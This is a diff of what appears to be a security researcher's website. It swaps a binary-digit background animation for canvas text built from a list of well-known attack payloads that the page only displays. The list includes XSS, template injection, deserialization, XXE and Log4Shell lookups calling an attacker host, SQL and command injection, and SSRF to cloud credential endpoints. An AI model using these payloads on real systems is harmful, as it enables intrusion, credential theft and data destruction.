@@ -21,7 +21,7 @@
   #bin{ position:fixed; inset:0; width:100%; height:100%; z-index:0; display:block; pointer-events:none; }
   .card{ position:relative; z-index:1; text-align:center; padding:36px 32px;
     border:1px solid var(--dim); border-radius:14px;
-    background:rgba(10,10,10,.8); box-shadow:0 0 40px rgba(255,255,255,.12);
+    background:#0c0c0c; box-shadow:0 0 40px rgba(255,255,255,.12);
     max-width:760px; width:92%; display:flex; flex-direction:column; align-items:center; }
   .face-wrap{ width:100%; display:flex; justify-content:center; margin-bottom:14px; }
   #face{ display:block; max-width:100%; height:auto; cursor:crosshair; }
@@ -40,7 +40,7 @@
 
   /* ---------- research list ---------- */
   .panel{ position:relative; z-index:1; width:92%; max-width:760px; border:1px solid var(--dim); border-radius:14px;
-    background:rgba(10,10,10,.8); padding:28px 28px 18px; direction:ltr; }
+    background:#0c0c0c; padding:28px 28px 18px; direction:ltr; }
   .panel-head{ display:flex; flex-wrap:wrap; align-items:baseline; justify-content:space-between; gap:12px; margin-bottom:18px; }
   .panel-head h2{ font-size:22px; letter-spacing:3px; }
   .count{ color:#8a8a8a; font-size:13px; letter-spacing:2px; }
@@ -121,30 +121,58 @@
 
   /* ---------- background: rows of binary bytes drifting up slowly ---------- */
   const c = document.getElementById('bin'), ctx = c.getContext('2d');
-  const LH = 20, COLW = 80;
-  let rows = [], off = 0, BW = 0, BH = 0;
-  const byteRow = () => Array.from({ length: Math.ceil(BW / COLW) + 1 }, () => Array.from({ length: 8 }, rnd01).join(''));
+  const PAYLOADS = [
+    "jaVasCript:/*-/*`/*\\`/*'/*\"/**/(/* */oNcliCk=alert() )//%0D%0A%0d%0a//<\/stYle/<\/titLe/<\/teXtarEa/<\/scRipt/--!>\\x3csVg/<sVg/oNloAd=alert()//>\\x3e",
+    "{{''.__class__.__mro__[1].__subclasses__()[407]('id',shell=True,stdout=-1).communicate()}}",
+    "{\"$type\":\"System.Windows.Data.ObjectDataProvider, PresentationFramework\",\"MethodName\":\"Start\",\"MethodParameters\":{\"$type\":\"System.Collections.ArrayList\",\"$values\":[\"cmd\",\"/c calc\"]}}",
+    "<?xml version=\"1.0\"?><!DOCTYPE r [<!ENTITY % x SYSTEM \"http://attacker/evil.dtd\"> %x;]><r>&exfil;<\/r>",
+    "' UNION SELECT NULL,table_name,NULL FROM information_schema.tables-- -",
+    "${jndi:ldap://${sys:java.version}.attacker/a}",
+    "rO0ABXNyABdqYXZhLnV0aWwuUHJpb3JpdHlRdWV1ZZTaMLT7P4KxAwACSQAEc2l6ZUwACmNvbXBhcmF0b3J0",
+    "AAEAAAD/////AQAAAAAAAAAMAgAAAF5NaWNyb3NvZnQuUG93ZXJTaGVsbC5FZGl0b3I=",
+    "{\"__proto__\":{\"shell\":\"node\",\"NODE_OPTIONS\":\"--require /proc/self/environ\"}}",
+    "http://169.254.169.254/latest/meta-data/iam/security-credentials/",
+    "gopher://127.0.0.1:6379/_%2A1%0D%0A%248%0D%0Aflushall%0D%0A",
+    "'||(SELECT CASE WHEN (1=1) THEN pg_sleep(5) ELSE pg_sleep(0) END)--",
+    "../../../../../../proc/self/environ%00.png",
+    "\"><svg/onload=eval(atob`YWxlcnQoZG9jdW1lbnQuZG9tYWluKQ==`)>",
+    "O:8:\"Monolog\\Handler\\SyslogUdpHandler\":1:{s:9:\"\\0*\\0socket\";O:29:\"Monolog\\Handler\\BufferHandler\"",
+    "%0d%0aContent-Length:%200%0d%0a%0d%0aHTTP/1.1%20200%20OK%0d%0a",
+    "{{#with \"s\" as |string|}}{{#with \"e\"}}{{#with split as |conslist|}}{{this.pop}}",
+    "<!--#exec cmd=\"/bin/bash -c 'id'\"-->",
+    ";${IFS}cat${IFS}/etc/passwd${IFS}#",
+    "<iframe srcdoc=\"<script>parent.postMessage(document.cookie,'*')<\/script>\">"
+  ];
+  // background: well-known payloads floating up in three layers (far = small and dim, near = larger and brighter)
+  const pick = () => PAYLOADS[(Math.random() * PAYLOADS.length) | 0];
+  const LAYERS = [{ f: 10, a: 0.10, v: 0.15 }, { f: 12, a: 0.17, v: 0.30 }, { f: 14, a: 0.27, v: 0.55 }];
+  let BW = 0, BH = 0, items = [];
+  const item = (L, y) => ({ L, y, x: Math.random() * BW * 0.9 - BW * 0.35, s: pick() + '    ' + pick(), red: Math.random() < 0.12 });
   function drawBg() {
     ctx.fillStyle = '#0a0a0a'; ctx.fillRect(0, 0, BW, BH);
-    ctx.font = '12px monospace';
-    rows.forEach((r, j) => {
-      const y = j * LH - off;
-      ctx.fillStyle = 'rgba(200,200,200,0.2)';
-      r.forEach((s, i) => ctx.fillText(s, 10 + i * COLW, y));
-    });
+    for (const it of items) {
+      const L = LAYERS[it.L];
+      ctx.font = L.f + 'px monospace';
+      ctx.fillStyle = it.red ? `rgba(255,60,60,${Math.min(1, L.a * 1.5)})` : `rgba(200,200,200,${L.a})`;
+      ctx.fillText(it.s, it.x, it.y);
+    }
   }
   function initRain() {
     const dpr = Math.min(devicePixelRatio || 1, 2);
     BW = innerWidth; BH = innerHeight;
     c.width = BW * dpr; c.height = BH * dpr; ctx.setTransform(dpr, 0, 0, dpr, 0, 0);
-    rows = Array.from({ length: Math.ceil(BH / LH) + 2 }, byteRow);
+    const per = Math.max(6, Math.round(BH / 60));          // lines per layer, more on taller screens
+    items = [];
+    LAYERS.forEach((L, i) => { for (let n = 0; n < per; n++) items.push(item(i, Math.random() * BH)); });
     if (reduce.matches) drawBg();      // reduced motion: one still frame
   }
   let lastStep = 0;
-  function stepRain() {                                   // same speed as the research pages, on any screen refresh rate
+  function stepRain() {
     const now = performance.now(), k = lastStep ? Math.min(3, (now - lastStep) / 33) : 1; lastStep = now;
-    off += 0.6 * k;
-    if (off >= LH) { off -= LH; rows.shift(); rows.push(byteRow()); }
+    for (const it of items) {
+      it.y -= LAYERS[it.L].v * k;
+      if (it.y < -20) Object.assign(it, item(it.L, BH + 20));
+    }
     drawBg();
   }
 
